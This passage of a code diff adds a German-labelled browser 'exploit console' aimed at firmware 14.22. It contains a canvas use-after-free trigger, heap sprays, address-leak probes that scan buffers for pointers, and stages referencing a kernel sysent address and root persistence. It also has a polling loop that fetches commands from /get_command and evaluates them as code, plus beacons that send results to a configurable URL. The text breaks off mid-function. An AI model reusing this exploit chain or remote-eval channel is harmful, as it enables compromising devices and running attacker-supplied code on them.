+      <button type="button" id="btn-lab-mem">Speicher</button>
+      <button type="button" id="btn-lab-gc">GC-Probe</button>
+      <button type="button" id="btn-lab-repro">UAF-Diagnose ×5</button>
+      <button type="button" id="btn-lab-report">Bericht JSON</button>
+      <button type="button" id="btn-lab-clear">Verlauf leeren</button>
+    </div>
+    <div class="btn-row" style="margin-top:8px">
+      <label class="field">Klasse<select id="lab-class"><option value="note">Notiz</option><option value="js_exception">JS Exception</option><option value="no_crash">kein Absturz</option><option value="unknown">unklar</option></select></label>
+      <input type="text" id="lab-note" placeholder="Notiz zum Lauf, kein Skript" spellcheck="false" style="flex:1;min-width:180px">
+      <button type="button" id="btn-lab-note">Notiz speichern</button>
+    </div>
+    <div class="table-scroll">
+      <table class="ref-table" id="lab-feature-table">
+        <thead><tr><th>Check</th><th>vorhanden</th><th>Detail</th></tr></thead>
+        <tbody id="lab-feature-body"></tbody>
+      </table>
+    </div>
+    <pre class="term short" id="lab-term" style="margin-top:8px"></pre>
+    <div class="stage-head" style="margin-top:10px"><h3 style="font-size:12px;color:var(--muted)">VERLAUF</h3><span class="pill info" id="lab-count">0</span></div>
+    <div id="lab-history" style="max-height:180px;overflow:auto"></div>
+  </section>
+
+  <section class="stage-grid" id="sec-console">
+    <div class="card">
+      <div class="stage-head"><h2>SESSION TERMINAL</h2><span class="pill" id="term-line-count">0 LINES</span></div>
+      <pre class="term" id="session-terminal"></pre>
+    </div>
+    <div class="card">
+      <div class="stage-head"><h2>SESSION STATUS</h2><span class="pill proven" id="st-status-pill">BEREIT</span></div>
+      <div class="kv-grid">
+        <div class="kv-box"><div class="kv-k">STATUS</div><div class="kv-v" id="kv-status">BEREIT</div></div>
+        <div class="kv-box"><div class="kv-k">MODE</div><div class="kv-v" id="kv-mode">SAFE</div></div>
+        <div class="kv-box"><div class="kv-k">CLASS</div><div class="kv-v" id="kv-class">-</div></div>
+        <div class="kv-box"><div class="kv-k">COUNT</div><div class="kv-v" id="kv-count">0</div></div>
+        <div class="kv-box"><div class="kv-k">REAL_UAF</div><div class="kv-v" id="kv-uaf">-</div></div>
+        <div class="kv-box"><div class="kv-k">ALIAS</div><div class="kv-v" id="kv-alias">-</div></div>
+        <div class="kv-box"><div class="kv-k">VICTIM_IDX</div><div class="kv-v" id="kv-vidx">-</div></div>
+        <div class="kv-box"><div class="kv-k">SPRAY_LEN</div><div class="kv-v" id="kv-slen">0</div></div>
+      </div>
+      <div class="btn-row">
+        <button type="button" data-drawer="debug">Debug</button>
+        <button type="button" data-drawer="arsenal">Arsenal</button>
+        <button type="button" data-drawer="deadends">Sackgassen</button>
+        <button type="button" data-drawer="handbook">Handbuch</button>
+        <button type="button" id="btn-cmd-focus">Focus CMD</button>
+      </div>
+      <div class="btn-row" style="margin-top:8px">
+        <input type="text" id="cmd-input" placeholder="expr or block" spellcheck="false">
+        <button type="button" id="btn-cmd-run">Run</button>
+      </div>
+      <div class="drawer" id="drawer-box"></div>
+    </div>
+  </section>
+
+  <section class="card" id="sec-matrix">
+    <h2>Referenz-Matrix & Diagnose-Leitfaden (FW 14.22)</h2>
+    <p class="sub">Beta3-Matrix plus V8. Ein Lauf-Badge heißt nicht, dass ein Exploit steht. Primitive bleiben BLOCKED.</p>
+    <div class="table-scroll">
+      <table class="ref-table">
+        <thead><tr><th>Bereich/Stage</th><th>Konfiguration/Pattern</th><th>Erwartung/Ergebnis</th><th>Bewertung</th></tr></thead>
+        <tbody>
+          <tr><td>Shell Polling & Beacon</td><td>Polling default OFF. Beacon an /send_result.</td><td>Kein Poll bis Toggle. NONE/NOOP/IDLE/NULL/UNDEFINED verworfen.</td><td>MANUELL</td></tr>
+          <tr><td>Stage 1 Real UAF</td><td>bitmaprenderer + alpha getter (A), optional desync / 2d.</td><td>Log ok, alphaFired, outer!==inner. Kein IP.</td><td>DIAGNOSE</td></tr>
+          <tr><td>Stage 2 Reclaim Spray</td><td>Canvas 1x1 768B, Count 50. SAFE deckelt &gt;100 auf 50.</td><td>N Canvas 16×16 plus Scan-ArrayBuffer.</td><td>DIAGNOSE</td></tr>
+          <tr><td>Stage 2/3 High Spray</td><td>Count ≥ 200 oder Cross-Type-Reclaim.</td><td>Warnung. Getrennte Backing-Stores.</td><td>RISK</td></tr>
+          <tr><td>M5-2w-FIXED</td><td>victim 2×2 RGBA, alias Read-Back.</td><td>FULL_ALIAS nur bei gleichen 8 Bytes.</td><td>EHRLICH</td></tr>
+          <tr><td>CVE-Abgleich</td><td>Baseline Safari 17.0.</td><td>TEST schreibt [BUGTEST]. Kein PoC-Fetch.</td><td>MANUELL</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </section>
+
+  <div class="footer-note">KERLAPSE 14.22 EXPLOIT CONSOLE V8 + BETA3</div>
+</div>
+<script>
+(function () {
+  window._verify_spray = [];
+  window._addrof_pool = [];
+  window._brx = [];
+  window._imd = [];
+  window._p2d = [];
+  window._ld = [];
+
+  var state = { sessionId: "", status: "BEREIT", mode: "SAFE", cls: "-", count: 0, realUaf: "-", alias: "-", victimIdx: "-", sprayLen: 0, lines: [], shown: [] };
+  var sprayRefs = [], pollTimer = null, booted = false, bootedAt = Date.now(), chainRunning = false;
+  var bugs = [];
+
+  function $(id) { return document.getElementById(id); }
+  function selectedRadio(name) { var el = document.querySelector('input[name="' + name + '"]:checked'); return el ? el.value : null; }
+  function classBytes(label) { var m = String(label || "").match(/(\d+)B/); return m ? Number(m[1]) : 768; }
+
+  function appendTerm(msg, forceShow) {
+    var line = "[" + new Date().toISOString().slice(11, 19) + "] " + msg;
+    state.lines.push(line);
+    if (forceShow) state.shown.push(line);
+    var cnt = $("term-line-count");
+    if (cnt) cnt.textContent = state.lines.length + " LINES";
+    if (forceShow) {
+      var el = $("session-terminal");
+      if (el) { el.textContent = state.shown.join("\n"); el.scrollTop = el.scrollHeight; }
+    }
+  }
+
+  function telemetryOn() { var sel = $("sel-telemetry"); return !sel || sel.value === "ON"; }
+
+  function sendBeaconResult(tag, payload, customUrl, showInTerminal) {
+    var urlInput = $("beacon-url");
+    var targetUrl = customUrl || (urlInput && urlInput.value) || "/send_result";
+    var body = JSON.stringify({ tag: tag, payload: payload, session: state.sessionId, t: Date.now() });
+    if (showInTerminal) appendTerm("[BEACON] " + tag + " " + body, true);
+    if (!telemetryOn()) { if (showInTerminal) appendTerm("[BEACON] suppressed telemetry=OFF", true); return false; }
+    try { if (navigator.sendBeacon) { var blob = new Blob([body], { type: "application/json" }); if (navigator.sendBeacon(targetUrl, blob)) return true; } } catch (e) {}
+    try { fetch(targetUrl, { method: "POST", headers: { "Content-Type": "application/json" }, body: body, keepalive: true }).catch(function () {}); } catch (e2) {}
+    return false;
+  }
+
+  function isIdleCommand(raw) {
+    if (raw == null) return true;
+    var s = String(raw).trim().toUpperCase();
+    return s === "" || s === "NONE" || s === "NOOP" || s === "IDLE" || s === "NULL" || s === "UNDEFINED";
+  }
+
+  function evalExprOrBlock(codeStr) {
+    var s = String(codeStr);
+    var hasSemi = s.indexOf(";") !== -1;
+    var kw = /\b(return|for|while|if|switch|try|var|let|const)\b/.test(s);
+    if (!hasSemi && !kw) return new Function("return (" + s + ")")();
+    return new Function(s)();
+  }
+
+  function runCode(code, showInTerminal) {
+    if (isIdleCommand(code)) return;
+    try {
+      var result = evalExprOrBlock(code);
+      var shown; try { shown = typeof result === "string" ? result : JSON.stringify(result); } catch (e0) { shown = String(result); }
+      if (showInTerminal) appendTerm("[EVAL-OK] " + shown, true);
+      return result;
+    } catch (e) { if (showInTerminal) appendTerm("[EVAL-ERR] " + (e && e.message ? e.message : String(e)), true); }
+  }
+
+  function renderStatus() {
+    function set(id, v) { var el = $(id); if (el) el.textContent = v == null || v === "" ? "-" : String(v); }
+    set("meta-session", state.sessionId || "……");
+    set("kv-status", state.status); set("kv-mode", state.mode); set("kv-class", state.cls);
+    set("kv-count", state.count); set("kv-uaf", state.realUaf); set("kv-alias", state.alias);
+    set("kv-vidx", state.victimIdx); set("kv-slen", state.sprayLen);
+    var st = $("st-status-pill"); if (st) st.textContent = state.status || "BEREIT";
+  }
+
+  function setMode(mode) {
+    state.mode = mode;
+    var pill = $("meta-mode");
+    if (pill) { pill.textContent = mode; pill.className = "pill" + (mode === "AGG" ? " neg" : mode === "SAFE" ? "" : " risk"); }
+    renderStatus();
+  }
+
+  function setStageBadge(n, text, kind) {
+    var el = $("st" + n + "-badge"); if (!el) return;
+    el.textContent = text; el.className = "pill" + (kind ? " " + kind : "");
+  }
+
+  function initSessionId() {
+    var id = "";
+    try {
+      var q = new URLSearchParams(location.search).get("session");
+      id = q || localStorage.getItem("kl_v7_session_id") || "";
+      if (!id) {
+        var alphabet = "ABCDEFGHJKLMNPQRSTUVWXYZ23456789"; id = "KL7-";
+        for (var i = 0; i < 6; i++) id += alphabet[Math.floor(Math.random() * alphabet.length)];
+      }
+      localStorage.setItem("kl_v7_session_id", id);
+    } catch (e) { if (!id) id = "KL7-LOCAL"; }
+    state.sessionId = id;
+  }
+
+  function initVictimAlias() {
+    var a = document.createElement("canvas"); a.width = 64; a.height = 64;
+    var b = document.createElement("canvas"); b.width = 64; b.height = 64;
+    window.victim = a.getContext("2d"); window.alias = b.getContext("2d");
+    state.alias = window.alias ? "ready" : "fail";
+    var idx = $("s4-victim-idx"); state.victimIdx = idx ? String(idx.value) : "4";
+    var pill = $("kl-ctx-status");
+    if (pill) { var ok = !!(window.victim && window.alias); pill.textContent = ok ? "VICTIM/ALIAS: READY" : "VICTIM/ALIAS: FAIL"; pill.className = ok ? "pill proven" : "pill neg"; }
+    renderStatus();
+    return { victim: !!window.victim, alias: !!window.alias };
+  }
+
+  function triggerBitmapUaf(opt) {
+    var alphaFired = false, desyncFired = false, innerCtx = null;
+    var cOuter = document.createElement("canvas"); cOuter.width = 64; cOuter.height = 64;
+    var attr = {};
+    if (opt === "A" || opt === "C") {
+      Object.defineProperty(attr, "alpha", { configurable: true, get: function () { alphaFired = true; innerCtx = document.createElement("canvas").getContext("2d"); return true; } });
+    }
+    if (opt === "B" || opt === "C" || opt === "D") {
+      Object.defineProperty(attr, "desynchronized", { configurable: true, get: function () { desyncFired = true; if (!innerCtx) innerCtx = document.createElement("canvas").getContext("2d"); return false; } });
+    }
+    var outerCtx = null;
+    try { outerCtx = opt === "D" ? cOuter.getContext("2d", attr) : cOuter.getContext("bitmaprenderer", attr); } catch (e) { outerCtx = null; }
+    return { ok: Boolean(outerCtx), alphaFired: alphaFired, desyncFired: desyncFired, diffCtx: Boolean(outerCtx && innerCtx && outerCtx !== innerCtx), opt: opt };
+  }
+
+  function doSpray(count, clsLabel, showInTerminal) {
+    var n = Math.max(0, count | 0);
+    var bytes = classBytes(clsLabel);
+    for (var i = 0; i < n; i++) {
+      var c = document.createElement("canvas"); c.width = 16; c.height = 16;
+      var ctx = c.getContext("2d");
+      if (ctx) { ctx.fillStyle = "rgb(" + (i & 255) + "," + ((i * 7) & 255) + ",128)"; ctx.fillRect(0, 0, 16, 16); }
+      var entry = { canvas: c, ctx: ctx, i: i, cls: clsLabel, ab: new ArrayBuffer(bytes) };
+      sprayRefs.push(entry); window._verify_spray.push(entry);
+    }
+    state.count = n; state.cls = clsLabel; state.sprayLen = window._verify_spray.length;
+    renderStatus();
+    if (showInTerminal) appendTerm("[SPRAY] class=" + clsLabel + " n=" + n + " canvas=16x16 ab=" + bytes + " total=" + state.sprayLen, true);
+    return n;
+  }
+
+  function runM5Fixed(include16b, showInTerminal) {
+    if (!window.victim || !window.alias) initVictimAlias();
+    var patch = new ImageData(2, 2);
+    var pattern = [170,170,170,255, 171,171,171,255, 172,172,172,255, 173,173,173,255];
+    for (var i = 0; i < pattern.length; i++) patch.data[i] = pattern[i];
+    window.victim.fillStyle = "#ff00aa"; window.victim.fillRect(0, 0, 4, 4);
+    window.victim.putImageData(patch, 0, 0);
+    if (window.victim.canvas) { try { window.victim.drawImage(window.victim.canvas, 0, 0); } catch (eSync) {} }
+    var vFull = Array.from(window.victim.getImageData(0, 0, 2, 2).data);
+    var aFull = Array.from(window.alias.getImageData(0, 0, 2, 2).data);
+    var match = JSON.stringify(vFull.slice(0, 8)) === JSON.stringify(aFull.slice(0, 8));
+    var statusCode;
+    if (match) statusCode = "ok_m5_2w_FULL_ALIAS";
+    else if (aFull[0] === 0 && aFull[4] === 0) statusCode = "err_alias_zeroed";
+    else if (aFull[0] === 170 && aFull[4] === 0) statusCode = "err_partial_alias";
+    else statusCode = "err_unexpected_data";
+    var payload = { statusCode: statusCode, match: match, victim8: vFull.slice(0, 8), alias8: aFull.slice(0, 8) };
+    if (include16b) { payload.victim16 = vFull; payload.alias16 = aFull; }
+    if (showInTerminal) {
+      appendTerm("[M5-2w-FIXED] " + statusCode + " match=" + match, true);
+      appendTerm("[M5] victim8=" + JSON.stringify(payload.victim8), true);
+      appendTerm("[M5] alias8=" + JSON.stringify(payload.alias8), true);
+    }
+    sendBeaconResult("[M5-2w-FIXED]", payload, null, false);
+    state.realUaf = statusCode; renderStatus();
+    return payload;
+  }
+
+  function applyAutoResetIfEnabled() {
+    var mode = ($("sel-autoreset") && $("sel-autoreset").value) || "OFF";
+    if (mode === "SOFT") appendTerm("[AUTO-RESET] SOFT", true);
+    else if (mode === "HARD") {
+      window._verify_spray = []; sprayRefs = []; state.sprayLen = 0; state.count = 0;
+      initVictimAlias(); appendTerm("[AUTO-RESET] HARD", true); renderStatus();
+    }
+  }
+
+  function resetAllStages() {
+    state.status = "BEREIT"; setMode("SAFE"); state.cls = "-"; state.count = 0; state.realUaf = "-";
+    window._verify_spray = []; sprayRefs = []; state.sprayLen = 0; initVictimAlias();
+    for (var i = 1; i <= 8; i++) setStageBadge(i, "IDLE", "");
+    document.querySelectorAll("#sec-autopilot .btn-row button").forEach(function (b) { b.classList.remove("active"); });
+    var safe = $("btn-safe-chain"); if (safe) safe.classList.add("active");
+    renderStatus(); appendTerm("[*] RESET ALL STAGES", true);
+  }
+
+  function pollOnce(showNoop) {
+    return fetch("/get_command", { cache: "no-store" }).then(function (res) {
+      if (!res.ok) { if (showNoop) appendTerm("[POLL] no endpoint (" + res.status + ")", true); return; }
+      return res.text().then(function (text) {
+        var cmd = String(text || "").trim();
+        if (isIdleCommand(cmd)) { if (showNoop) appendTerm("[POLL] IDLE", true); return; }
+        if (dispatchRegistry(cmd)) return;
+        runCode(cmd, true);
+      });
+    }).catch(function (e) { if (showNoop) appendTerm("[POLL-ERR] " + (e && e.message ? e.message : String(e)), true); });
+  }
+
+  function dispatchRegistry(cmd) {
+    try {
+      if (cmd.charAt(0) !== "{") return false;
+      var obj = JSON.parse(cmd);
+      if (obj && obj.fn && window.Registry && typeof window.Registry[obj.fn] === "function") {
+        var args = obj.args || [];
+        var r = window.Registry[obj.fn].apply(window.Registry, args);
+        appendTerm("[DISPATCH] " + obj.fn + " → " + JSON.stringify(r).slice(0, 200), true);
+        return true;
+      }
+    } catch (e) {}
+    return false;
+  }
+
+  function setPolling(active, announce) {
+    if (pollTimer) { clearInterval(pollTimer); pollTimer = null; }
+    var badge = $("kl-poll-badge"), btn = $("btn-poll-toggle");
+    if (badge) { badge.textContent = active ? "POLLING: ON" : "POLLING: OFF"; badge.className = active ? "pill proven" : "pill"; }
+    if (btn) { btn.textContent = active ? "Shell Polling: ON" : "Shell Polling: OFF"; btn.classList.toggle("active", !!active); }
+    if (active) pollTimer = setInterval(function () { pollOnce(false); }, 1500);
+    if (announce) appendTerm(active ? "[*] POLLING ON" : "[*] POLLING OFF", true);
+  }
+
+  function showTail(key) {
+    var needle = key === "M5" ? "[M5" : "STAGE-" + key;
+    var hits = state.lines.filter(function (l) { return l.indexOf(needle) !== -1; }).slice(-12);
+    if (!hits.length) appendTerm("[TAIL " + key + "] (no matches)", true);
+    else hits.forEach(function (l) { appendTerm("[TAIL] " + l, true); });
+  }
+
+  var drawerText = {
+    debug: "KERLAPSE DEBUG: M5-2w prüft 2x2-Read-Back und Alias-Gleichheit.",
+    arsenal: "KERNEL ARSENAL: Sysent-Referenz 0xffffffff81093780 ist Info-Marke. Gadgets unverified. Kein ROP.",
+    deadends: "SACKGASSEN: 200+ Sprays, Cross-Type-Reclaim → kein stabiler Addrof.",
+    handbook: "LABOR-HANDBUCH: 1. Session-ID → 2. Safe-Path (Stage 1-3, Count ≤ 50) → 3. M5-2w → 4. Addrof-Probes → 5. Primitives bleiben BLOCKED."
+  };
+
+  function openDrawer(key) {
+    var box = $("drawer-box"); if (!box) return;
+    if (box.dataset.key === key && box.classList.contains("open")) { box.classList.remove("open"); box.dataset.key = ""; return; }
+    box.dataset.key = key; box.textContent = drawerText[key] || ""; box.classList.add("open");
+  }
+
+  function runStage(stageNum, isAuto) {
+    var modeLabel = isAuto ? "AUTO" : "RUN";
+    try {
+      if (stageNum === 1) {
+        var v1 = selectedRadio("s1v") || "A";
+        var r1 = triggerBitmapUaf(v1);
+        appendTerm("[*] STAGE-1: variant=" + v1 + " mode=" + modeLabel + " ok=" + r1.ok + " alphaFired=" + r1.alphaFired + " outer!==inner=" + r1.diffCtx, true);
+        sendBeaconResult("[STAGE-1]", r1, null, false);
+        setStageBadge(1, modeLabel + ":" + v1, v1 === "D" ? "info" : "proven");
+        state.status = "STAGE-1";
+      } else if (stageNum === 2) {
+        var cls = $("s2-class") ? $("s2-class").value : "768B_1x1_same";
+        var inputCnt = $("s2-count") ? Number($("s2-count").value) || 0 : 0;
+        var radioCnt = selectedRadio("s2c");
+        var rawCnt = radioCnt != null ? Number(radioCnt) : inputCnt;
+        var requested = rawCnt;
+        if (state.mode === "SAFE" && rawCnt > 100) rawCnt = 50;
+        if (requested >= 200) appendTerm("[!] STAGE-2: high spray " + requested, true);
+        if (rawCnt !== requested) appendTerm("[!] STAGE-2: SAFE cap " + requested + " → " + rawCnt, true);
+        doSpray(rawCnt, cls, false);
+        appendTerm("[*] STAGE-2: class=" + cls + " count=" + rawCnt + " requested=" + requested + " mode=" + modeLabel, true);
+        sendBeaconResult("[STAGE-2]", { cls: cls, count: rawCnt, requested: requested }, null, false);
+        setStageBadge(2, modeLabel + ":" + rawCnt, requested >= 200 ? "risk" : "proven");
+        state.status = "STAGE-2";
+      } else if (stageNum === 3) {
+        var v3 = selectedRadio("s3v") || "A";
+        if (!window.victim) initVictimAlias();
+        var detail = "";
+        if (v3 === "A") { window.victim.lineWidth = 44.44444; detail = " lineWidth=" + window.victim.lineWidth; state.realUaf = "checked"; }
+        else if (v3 === "B") { window.victim.fillStyle = "#38bdf8"; detail = " fillStyle=" + window.victim.fillStyle; state.realUaf = "variant-B"; }
+        else { window.victim.globalAlpha = 0.5; detail = " globalAlpha=" + window.victim.globalAlpha; window.victim.globalAlpha = 1; state.realUaf = "variant-C"; }
+        appendTerm("[*] STAGE-3: variant=" + v3 + detail, true);
+        sendBeaconResult("[STAGE-3]", { variant: v3, realUaf: state.realUaf }, null, false);
+        setStageBadge(3, modeLabel + ":" + v3, v3 === "C" ? "info" : "proven");
+        state.status = "STAGE-3";
+      } else if (stageNum === 4) {
+        var v4 = selectedRadio("s4v") || "A";
+        var idx = $("s4-victim-idx") ? $("s4-victim-idx").value : "4";
+        var ad = $("s4-autodetect") ? $("s4-autodetect").value : "ON";
+        state.victimIdx = String(idx);
+        if (!window.victim || !window.alias) initVictimAlias();
+        var shared = false;
+        if (v4 === "A") {
+          var before = window.alias.lineWidth;
+          window.victim.save(); window.victim.lineWidth = 9.5; window.victim.restore();
+          shared = window.alias.lineWidth !== before;
+        } else {
+          window.victim.setLineDash([4, 2]);
+          shared = window.alias.getLineDash().length > 0;
+        }
+        appendTerm("[*] STAGE-4: variant=" + v4 + " victimIdx=" + idx + " autodetect=" + ad + " shared=" + shared, true);
+        sendBeaconResult("[STAGE-4]", { variant: v4, victimIdx: idx, autodetect: ad, shared: shared }, null, false);
+        setStageBadge(4, modeLabel + ":" + v4, shared ? "risk" : "info");
+        state.status = "STAGE-4";
+      } else if (stageNum === 5) {
+        var v5 = selectedRadio("s5v") || "A";
+        var r5;
+        if (v5 === "A") r5 = window.eval(DBG_JS.RE);
+        else if (v5 === "B") r5 = window.eval(DBG_JS.RE2);
+        else r5 = triggerBitmapUaf("C");
+        appendTerm("[*] STAGE-5: variant=" + v5 + " " + JSON.stringify(r5), true);
+        sendBeaconResult("[STAGE-5]", { variant: v5, result: r5 }, null, false);
+        setStageBadge(5, modeLabel + ":" + v5, "info");
+        state.status = "STAGE-5";
+      } else if (stageNum === 6) {
+        var v6 = selectedRadio("s6v") || "A";
+        var saves = $("s6-saves") ? $("s6-saves").value : "200";
+        var probe;
+        if (v6 === "B") probe = AddrofProbe.strategy_abPointerScan();
+        else if (v6 === "C") probe = AddrofProbe.strategy_markerPropagation();
+        else if (v6 === "D") probe = { stack: stateStackLeak(Number(saves)), scan: AddrofProbe.strategy_abPointerScan(), marker: AddrofProbe.strategy_markerPropagation() };
+        else probe = stateStackLeak(Number(saves));
+        appendTerm("[*] STAGE-6: variant=" + v6 + " saves=" + saves + " ok=" + !!(probe && (probe.ok || (probe.stack && probe.stack.ok))), true);
+        sendBeaconResult("[STAGE-6]", { variant: v6, saves: saves, ok: !!(probe && probe.ok) }, null, false);
+        setStageBadge(6, modeLabel + ":" + v6, v6 === "D" ? "risk" : "info");
+        state.status = "STAGE-6";
+      } else if (stageNum === 7) {
+        setStageBadge(7, "ARMED-INFO", "info");
+        appendTerm("[*] STAGE-7: target=0xffffffff81093780 status=info_only", true);
+        sendBeaconResult("[STAGE-7]", { target: "0xffffffff81093780", status: "info_only" }, null, false);
+        state.status = "STAGE-7";
+      } else if (stageNum === 8) {
+        setStageBadge(8, "POST-INFO", "info");
+        appendTerm("[*] STAGE-8: ucred_root_persistence_info", true);
+        sendBeaconResult("[STAGE-8]", { status: "info_only" }, null, false);
+        state.status = "STAGE-8";
+      }
+    } catch (err) {
+      appendTerm("[STAGE-ERR] " + stageNum + " " + (err && err.message ? err.message : String(err)), true);
+      setStageBadge(stageNum, "ERR", "neg");
+    }
+    renderStatus();
+    if (isAuto) applyAutoResetIfEnabled();
+  }
+
+  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+
+  async function runChain(kind) {
+    if (chainRunning) { appendTerm("[CHAIN] already running", true); return; }
+    chainRunning = true;
+    try {
+      document.querySelectorAll("#sec-autopilot .btn-row button").forEach(function (b) { b.classList.remove("active"); });
+      if (kind === "SAFE") {
+        setMode("SAFE"); var b = $("btn-safe-chain"); if (b) b.classList.add("active");
+        appendTerm("[CHAIN] SAFE start", true);
+        for (var i = 1; i <= 8; i++) { runStage(i, true); await sleep(30); }
+        appendTerm("[CHAIN] SAFE done — primitives remain BLOCKED", true);
+      } else if (kind === "VERIFY") {
+        setMode("SAFE"); appendTerm("[CHAIN] VERIFY ONLY", true);
+        runStage(3, true); runM5Fixed(false, true); appendTerm("[CHAIN] VERIFY done", true);
+      } else if (kind === "USV") {
+        setMode("USV"); appendTerm("[CHAIN] PILOT USV", true);
+        runStage(1, true);
+        doSpray(24, "768B_imagedata_16x12", true); doSpray(24, "768B_ab", true);
+        var marker = AddrofProbe.strategy_markerPropagation();
+        appendTerm("[USV] marker ok=" + marker.ok, true);
+        appendTerm("[CHAIN] USV done — BLOCKED", true);
+      } else if (kind === "AGG") {
+        setMode("AGG"); appendTerm("[CHAIN] AGG start", true);
+        for (var j = 1; j <= 8; j++) { runStage(j, true); await sleep(30); }
+        appendTerm("[CHAIN] AGG done — BLOCKED", true);
+      }
+    } finally { chainRunning = false; state.status = "BEREIT"; renderStatus(); }
+  }
+
+  var DBG_JS = {
+    SH: "(function(){var c=document.createElement('canvas');c.width=16;c.height=16;var ctx=c.getContext('2d');ctx.fillStyle='#38bdf8';ctx.fillRect(0,0,16,16);var d=ctx.getImageData(0,0,1,1).data;return {op:'SH',px:[d[0],d[1],d[2],d[3]]};})()",
+    V96: "(function(){var arr=new Float64Array(96);for(var i=0;i<96;i++)arr[i]=i+0.25;return {op:'V96',len:arr.length,head:[arr[0],arr[1],arr[2],arr[3]],bytes:arr.byteLength};})()",
+    SSR: "(function(){if(!window.alias)return {op:'SSR',err:'no alias'};var n=8;for(var i=0;i<n;i++)window.alias.save();for(var j=0;j<n;j++)window.alias.restore();return {op:'SSR',saves:n,restored:n};})()",
+    PRE15: "(function(){var c=document.createElement('canvas');c.width=15;c.height=15;var ctx=c.getContext('2d');ctx.fillStyle='rgb(170,171,172)';ctx.fillRect(0,0,15,15);var d=ctx.getImageData(0,0,1,1).data;window._pre15={canvas:c,ctx:ctx};return {op:'PRE15',px:[d[0],d[1],d[2],d[3]]};})()",
+    BRX3: "(function(){var list=[];for(var i=0;i<3;i++){var c=document.createElement('canvas');c.width=16;c.height=12;var ctx=null;try{ctx=c.getContext('bitmaprenderer');}catch(e){ctx=null;}list.push({canvas:c,ctx:ctx,ab:new ArrayBuffer(768)});}window._brx=list;return {op:'BRX3',n:list.length};})()",
+    IMD: "(function(){var blobs=[];for(var i=0;i<8;i++){var id=new ImageData(16,12);id.data[0]=170;id.data[4]=171;blobs.push({obj:id,ab:id.data.buffer});}window._imd=blobs;return {op:'IMD',n:blobs.length,bytes:blobs[0].ab.byteLength};})()",
+    P2D: "(function(){var list=[];for(var i=0;i<8;i++){var c=document.createElement('canvas');c.width=16;c.height=16;var ctx=c.getContext('2d');ctx.fillStyle='#112233';ctx.fillRect(0,0,16,16);list.push({obj:c,ctx:ctx,ab:new ArrayBuffer(1024)});}window._p2d=list;return {op:'P2D',n:list.length};})()",
+    LDA: "(function(){var list=[];for(var i=0;i<6;i++){var ab=new ArrayBuffer(768);var f=new Float64Array(ab);f[0]=1.5;list.push({obj:f,ab:ab});}window._ld=list;return {op:'LDA',n:list.length,b0:new Float64Array(list[0].ab)[0]};})()",
+    LWR: "(function(){if(!window.victim)return {op:'LWR',err:'no victim'};window.victim.lineWidth=44.44444;return {op:'LWR',lineWidth:window.victim.lineWidth};})()",
+    RE: "(function(){if(!window.victim)return {op:'RE',err:'no victim'};var fired=0;var arr=[];Object.defineProperty(arr,'0',{configurable:true,get:function(){fired++;try{window.victim.setLineDash(new Array(50).fill(7.7));}catch(e){}return 1.5;}});arr.length=1;try{window.victim.setLineDash(arr);}catch(e){}var dash=window.victim.getLineDash();var a=1;try{a=window.victim.getTransform().a;}catch(e2){a=null;}return {op:'RE',fired:fired,dashLen:dash.length,dash0:dash[0],transform_a:a};})()",
+    RE2: "(function(){if(!window.alias)return {op:'RE2',err:'no alias'};var fired=0;var arr=[];Object.defineProperty(arr,'0',{configurable:true,get:function(){fired++;window.alias.lineWidth=3.14159;return 2.5;}});arr.length=1;try{window.alias.setLineDash(arr);}catch(e){}return {op:'RE2',fired:fired,lineWidth:window.alias.lineWidth};})()",
+    VICTIM_SET: "(function(){if(!window.victim)return {op:'VICTIM_SET',err:'no victim'};window.victim.fillStyle='#ff00aa';window.victim.fillRect(0,0,4,4);window.victim.lineWidth=2;return {op:'VICTIM_SET',fillStyle:String(window.victim.fillStyle),lineWidth:window.victim.lineWidth};})()",
+    CLASSES: "(function(){return {op:'CLASSES',victim:window.victim?window.victim.constructor.name:null,alias:window.alias?window.alias.constructor.name:null,spray:(window._verify_spray||[]).length};})()",
+    VIDX: "(function(){return {op:'VIDX',victimIdx:state.victimIdx};})()"
+  };
+
+  function f2hex(f) {
+    var buf = new ArrayBuffer(8); var f64 = new Float64Array(buf); var u32 = new Uint32Array(buf);
+    f64[0] = Number(f); return "0x" + u32[1].toString(16).padStart(8, "0") + u32[0].toString(16).padStart(8, "0");
+  }
+  function isPointerLike(v) { return typeof v === "number" && isFinite(v) && v !== 0 && Math.abs(v) > 1e10 && Math.abs(v) < 1e15; }
+
+  function stateStackLeak(saves) {
+    var n = Number(saves) || 8; if (n > 400) n = 400;
+    if (!window.alias) initVictimAlias();
+    for (var i = 0; i < n; i++) window.alias.save();
+    var abs = [], per = 4;
+    for (var sz = 1024; sz <= 8192; sz += 1024) {
+      for (var k = 0; k < per; k++) { var ab = new ArrayBuffer(sz); abs.push(ab); window._addrof_pool.push({ ab: ab }); }
+    }
+    var hits = [], total = 0;
+    for (var a = 0; a < abs.length; a++) {
+      var f = new Float64Array(abs[a]); total += f.length;
+      for (var j = 0; j < f.length; j++) { if (isPointerLike(f[j])) hits.push({ index: j, hex: f2hex(f[j]) }); if (hits.length >= 8) break; }
+      if (hits.length >= 8) break;
+    }
+    for (i = 0; i < n; i++) { try { window.alias.restore(); } catch (e) { break; } }
+    return { ok: hits.length > 0, strategy: "state_stack_leak", saves: n, abs_allocated: abs.length, hits: hits, total: total };
+  }
+
+  function readCtx(which) {
+    var ctx = (which === "alias" || which === "a") ? window.alias : window.victim;
+    if (!ctx) return { which: which, err: "no context" };
+    var dash = []; try { dash = ctx.getLineDash().slice(0, 8); } catch (e) { dash = []; }
+    return { which: which, lineWidth: ctx.lineWidth, fillStyle: String(ctx.fillStyle), globalAlpha: ctx.globalAlpha, lineDash: dash };
+  }
+
+  var AddrofProbe = {
+    results: [], _lines: [],
+    _isPointerLike: isPointerLike, _f2hex: f2hex,
+    log: function (msg) {
+      this._lines.push(msg);
+      var el = $("ar-term"); if (el) { el.textContent = this._lines.join("\n"); el.scrollTop = el.scrollHeight; }
+    },
+    _collectABs: function () {
+      var out = [];
+      var pools = [window._verify_spray, window._brx, window._imd, window._p2d, window._ld, window._addrof_pool];
+      for (var p = 0; p < pools.length; p++) {
+        var pool = pools[p]; if (!pool) continue;
+        for (var i = 0; i < pool.length; i++) {
+          var item = pool[i]; if (!item) continue;
+          if (item instanceof ArrayBuffer) out.push(item);
+          else if (item.ab instanceof ArrayBuffer) out.push(item.ab);
+          else if (item.obj instanceof ArrayBuffer) out.push(item.obj);
